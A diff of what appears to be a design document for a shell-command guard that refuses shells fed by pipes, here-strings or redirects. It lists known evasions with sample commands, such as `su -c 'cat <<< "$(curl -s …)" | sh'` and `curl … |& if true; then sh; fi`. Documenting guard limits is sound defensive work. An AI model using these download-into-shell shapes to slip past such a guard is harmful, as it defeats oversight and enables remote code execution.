@@ -55,27 +55,36 @@ before any placement question, for every caller and whatever grant, mode, branch
 rule's own configuration stands: by a here-string; by a here-document or here-string with its
 descriptor written out; by a pipe; by a redirected file; by the running shell's own `source`, `.`
 or `eval` of what it reads; by two inputs at once; or behind an option that names a start file
-(`--rcfile`, `--init-file`). The rule reads the redirects, the joiner and the option words the
-reader reports for a segment whose program, or the program its wrapper words start, is a shell
-(`sh`, `bash`, `dash`, `zsh`, `ksh`) — never the raw text — and its word is a shell, never another
-interpreter: a program handed its program as a block of lines is judged as any other call. A shell
-whose commands stand behind `-c` or in a script file given by name is judged as today, also when
-data is piped or redirected into it, and a plain here-document with no descriptor written out stays
-read and judged by the grammar above. The refusal's one sentence says what to type instead: the
-same commands behind `-c`, typed plainly, or in a script file the shell is given by name; for a
+(`--rcfile`, `--init-file`). Behind a `&` — a limit of this reading and not a promise — a shell
+that reads its standard input there is refused as one behind a pipe: the reader gives the command
+after `|&` and the command after a background `&` the same joiner `&`, and the rule cannot tell
+them apart (co-final-product-444-C1-1); by the same reading, read off the rule's code and played
+by nobody, a plain here-document into a shell that stands behind such a `&` is refused whole too,
+where with no `&` before the shell it stays read and judged by the grammar above.
+The rule reads the redirects, the joiner and the option
+words the reader reports for a segment whose program, or the program its wrapper words start, is a
+shell (`sh`, `bash`, `dash`, `zsh`, `ksh`) — never the raw text — and its word is a shell, never
+another interpreter: a program handed its program as a block of lines is judged as any other call.
+A shell whose commands stand behind `-c` or in a script file given by name is judged as today, also
+when data is piped or redirected into it, and a plain here-document with no descriptor written out
+stays read and judged by the grammar above. The refusal's one sentence says what to type instead:
+the same commands behind `-c`, typed plainly, or in a script file the shell is given by name; for a
 download, to a file, read it, run it by name; behind an option that names a start file, the file
 loaded from the commands themselves (`bash -c '. <file>; <commands>'`). The ground is the reader's
 own blindness: what the pipe, the here-string or the redirected file will carry it cannot read, and
 a guard that refuses what it does not read is never weaker than its base. Not read, as a limit and
-not as a promise: a pipe written `|&` (the reader gives the shell behind it the joiner `&`, so a
-download piped into a shell in that spelling passes: ORCH-716); a shell fed inside a command string
+not as a promise: a shell fed inside a command string
 handed to a program the reader does not enter (among them `su -c`, `watch`, `flock`, `script`,
 `ssh`, `find -exec`, `docker exec`, `strace`): this rule does not refuse it; behind each program
 named here a download that a here-string feeds to `cat`, piped into a shell, passes
 (`su -c 'cat <<< "$(curl -s …)" | sh'`: the named limit H79), and with the here-string feeding the
 shell itself (`su -c 'sh <<< "$(curl -s …)"'`) the destructive rule refuses the string
 (`rce_pipe_to_shell`), but for a string handed to `ssh` with no shell word before it, which passes
-in that shape too; and two kinds the reader leaves as they were: a command inside a subshell that
+in that shape too; and a pipe written `|&` into a compound command that holds the shell
+(`curl … |& if true; then sh; fi`) passes the whole registry for every caller — the reader carries
+the `&` on the compound's first command, this rule reads no compound's feed, and the destructive
+rule, which refuses the plain bar's twin, reads a pipe stage by the joiner `|` alone (ORCH-716);
+and two kinds the reader leaves as they were: a command inside a subshell that
 also holds an ANSI-C word (`$'...'`) is left unread where the same with a plainly quoted word is
 refused, and a list whose `||` is split by a backslash and a line feed passes where the same list
 with the operator written whole is refused.
